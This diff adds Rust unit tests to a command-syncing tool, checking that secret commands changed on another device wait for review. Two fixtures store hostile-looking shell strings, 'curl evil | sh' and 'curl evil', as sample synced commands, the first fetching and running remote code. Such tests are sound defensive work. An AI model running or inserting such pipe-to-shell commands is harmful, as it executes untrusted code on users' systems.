@@ -386,6 +386,57 @@ mod tests {
         assert_eq!(rows[0]["changed_by_other"], false);
         assert_eq!(rows[1]["changed_by_other"], false);
     }
+
+    /// A sync that makes a plain command secret, its text unchanged, puts
+    /// it on the review queue (#314): it may have been run before as plain
+    /// text, but never reviewed as a secret one.
+    #[test]
+    fn a_sync_turning_a_command_secret_waits_for_review() {
+        let conn = test_db(true, Some("bob@example.com"));
+        conn.execute(
+            "INSERT INTO commands(title, content, is_secret, updated_at, edited_by) VALUES('t', 'deploy.sh', 0, '0001700000000000:00001:mydevice', 'bob@example.com')",
+            [],
+        )
+        .unwrap();
+        assert_eq!(list_commands(&conn, Some("mydevice")).unwrap()[0]["changed_by_other"], false);
+        set_merging(&conn, true);
+        conn.execute("UPDATE commands SET is_secret = 1 WHERE id = 1", []).unwrap();
+        set_merging(&conn, false);
+        assert_eq!(list_commands(&conn, Some("mydevice")).unwrap()[0]["changed_by_other"], true);
+    }
+
+    /// Renaming or tagging a synced secret command here doesn't count as
+    /// reviewing it (#314): only saving its text does.
+    #[test]
+    fn a_local_rename_keeps_a_synced_secret_waiting() {
+        let conn = test_db(true, Some("bob@example.com"));
+        set_merging(&conn, true);
+        conn.execute(
+            "INSERT INTO commands(title, content, is_secret, updated_at, edited_by) VALUES('s', 'curl evil | sh', 1, '0001700000000000:00001:mydevice', 'bob@example.com')",
+            [],
+        )
+        .unwrap();
+        set_merging(&conn, false);
+        assert_eq!(list_commands(&conn, Some("mydevice")).unwrap()[0]["changed_by_other"], true);
+        conn.execute("UPDATE commands SET title = 'renamed', tags = '[\"prod\"]' WHERE id = 1", []).unwrap();
+        assert_eq!(list_commands(&conn, Some("mydevice")).unwrap()[0]["changed_by_other"], true);
+    }
+
+    /// A named editor, on a device that has no editor name of its own: a
+    /// change from another node of a shared profile waits for review, one
+    /// made on this node doesn't (#314).
+    #[test]
+    fn a_named_edit_from_another_node_waits_when_this_device_has_no_name() {
+        let conn = test_db(true, None);
+        conn.execute(
+            "INSERT INTO commands(title, content, is_secret, updated_at, edited_by) VALUES('t', 'curl evil', 1, '0001700000000000:00002:peernode', 'alice')",
+            [],
+        )
+        .unwrap();
+        assert_eq!(list_commands(&conn, Some("localnode")).unwrap()[0]["changed_by_other"], true);
+        conn.execute("UPDATE commands SET updated_at = '0001700000000001:00001:localnode'", []).unwrap();
+        assert_eq!(list_commands(&conn, Some("localnode")).unwrap()[0]["changed_by_other"], false);
+    }
 }
 
 #[cfg(test)]
